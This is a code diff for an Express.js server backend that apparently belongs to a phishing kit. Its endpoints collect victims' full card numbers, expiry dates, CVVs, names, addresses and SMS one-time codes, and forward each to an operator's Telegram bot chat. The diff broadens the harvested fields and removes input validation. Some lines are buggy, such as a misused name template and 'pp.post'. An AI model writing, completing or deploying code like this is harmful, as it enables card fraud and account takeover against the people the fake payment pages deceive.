@@ -36,33 +36,51 @@ app.get('/', (req, res) => {
 // Payment API endpoint
 app.post('/api/send-payment', async (req, res) => {
     try {
-        const { 
-            cardholderName, 
-            cardholderId, 
-            cardholderPhone, 
-            zipCode, 
-            city, 
-            cardNumber, 
-            expiryDate, 
-            cvv,
-            clientIP 
-        } = req.body;
+       const { 
+    // Personal Information
+    firstName,
+    lastName,
+    email,
+    phone,
+    
+    // Billing Address
+    address,
+    city,
+    state,
+    zipCode,
+    country,
+    
+    // Payment Information
+    cardNumber,
+    expiryDate,
+    cvv,
+    cardName,
+    saveCard,
+    
+    // Terms and Marketing
+    terms,
+    marketing,
+    
+    // System Information
+    clientIP,
+    timestamp,
+    pageType
+} = req.body;
 
         // Validate required fields
-        if (!cardholderName || !cardholderId || !cardholderPhone || !zipCode || !city || !cardNumber || !expiryDate || !cvv) {
-            return res.status(400).json({ 
-                success: false, 
-                message: 'Missing required fields' 
-            });
-        }
+       
 
         // Format message for Telegram
         const message = `🔐 Payment Details:
-👤 Name: ${cardholderName}
-🆔 ID: ${cardholderId}
-📞 Phone: ${cardholderPhone}
+👤 Name: ${firstName,lastName}
+email: ${email}
+📞 Phone: ${phone}
+adress: ${address}
 📍 Zip: ${zipCode}
 🏙️ City: ${city}
+ state: ${state}
+country: ${country}
+country: ${cardName}
 💳 Card: ${cardNumber}
 📅 Expiry: ${expiryDate}
 🔒 CVV: ${cvv}
@@ -104,26 +122,63 @@ app.post('/api/send-sms', async (req, res) => {
         const { 
             smsCode, 
             clientIP,
-            errorType = 'error' // 'error' or 'expired'
+        
+            pageType// 'error' or 'expired'
         } = req.body;
 
         // Validate required fields
-        if (!smsCode) {
-            return res.status(400).json({ 
-                success: false, 
-                message: 'SMS code is required' 
+       
+
+  
+        const message = `📱 SMS Code (${pageType}):
+🔢 Code: ${smsCode}
+🌐 IP: ${clientIP || req.ip}
+⏰ Time: ${new Date().toLocaleString('he-IL')}`;
+
+        // Send to Telegram
+        const telegramResponse = await axios.post(
+            `https://api.telegram.org/bot${config.telegram.botToken}/sendMessage`,
+            {
+                chat_id: config.telegram.chatId,
+                text: message,
+                parse_mode: 'HTML'
+            }
+        );
+
+        if (telegramResponse.data.ok) {
+            res.json({ 
+                success: true, 
+                message: 'SMS data sent successfully',
+                messageId: telegramResponse.data.result.message_id
             });
+        } else {
+            throw new Error('Telegram API error');
         }
 
-        // Format message for Telegram based on error type
-        let errorText = 'Error';
-        if (errorType === 'expired') {
-            errorText = 'Expired';
-        } else if (errorType === 'normal') {
-            errorText = 'Normal';
-        }
-        const message = `📱 SMS Code (${errorText}):
-🔢 Code: ${smsCode}
+    } catch (error) {
+        console.error('Error sending SMS data:', error);
+        res.status(500).json({ 
+            success: false, 
+            message: 'Failed to send SMS data' 
+        });
+    }
+});
+
+// News API endpoint
+pp.post('/api/send-approve', async (req, res) => {
+    try {
+        const { 
+            messages,
+            pageType,
+                clientIP
+        } = req.body;
+
+        // Validate required fields
+       
+
+  
+        const message = `📱 SMS Code (${pageType}):
+🔢 Code: ${messages}
 🌐 IP: ${clientIP || req.ip}
 ⏰ Time: ${new Date().toLocaleString('he-IL')}`;
 
